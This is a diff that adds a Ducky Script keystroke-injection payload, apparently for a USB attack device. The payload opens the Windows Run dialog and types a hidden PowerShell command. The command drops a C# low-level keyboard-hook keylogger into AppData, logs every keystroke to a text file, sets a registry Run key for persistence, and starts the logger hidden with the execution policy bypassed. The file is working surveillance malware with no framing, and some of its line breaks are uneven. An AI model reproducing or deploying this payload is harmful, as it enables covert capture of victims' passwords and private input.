@@ -1,0 +1,37 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$p=$env:APPDATA+'\KLog';New-Item $p -ItemType
+STRING  Directory -Force|Out-Null;$sc=$p+'\l.ps1';$sc2=@'
+$c=@"
+using System;using System.IO;using
+STRING  System.Runtime.InteropServices;
+public class K3{
+[DllImport("user32")]static extern IntPtr
+STRING  SetWindowsHookEx(int id,Del d,IntPtr m,uint t);
+[DllImport("user32")]static extern IntPtr
+STRING  CallNextHookEx(IntPtr h,int c,IntPtr w,IntPtr l);
+[DllImport("kernel32")]static extern IntPtr
+STRING  GetModuleHandle(string n);
+delegate IntPtr Del(int c,IntPtr w,IntPtr l);static Del cb;static
+STRING  StreamWriter sw;static IntPtr hk;
+public static void Start(string f){sw=new
+STRING  StreamWriter(f,true);cb=OnK;hk=SetWindowsHookEx(13,cb,GetModuleHandle(null),0);
+System.Windows
+STRING .Forms.Application.Run();}
+static
+STRING  IntPtr OnK(int c,IntPtr w,IntPtr l){if(c==0){int
+STRING  k=Marshal.ReadInt32(l);
+sw.Write(((char)k).ToString());sw.Flush();}return
+STRING  CallNextHookEx(hk,c,w,l);}
+}
+"@
+Add-Type $c -ReferencedAssemblies
+STRING  System.Windows.Forms
+[K3]::Start("$env:APPDATA\KLog\k.txt")
+'@;Set-Content $sc $sc2 -Encoding
+STRING  utf8;reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v KLog /t REG_SZ /d
+STRING  "powershell -w hidden -nop -ep bypass -File $sc" /f|Out-Null;Start-Process powershell
+STRING  '-w','hidden','-nop','-ep','bypass','-File',$sc"
+ENTER
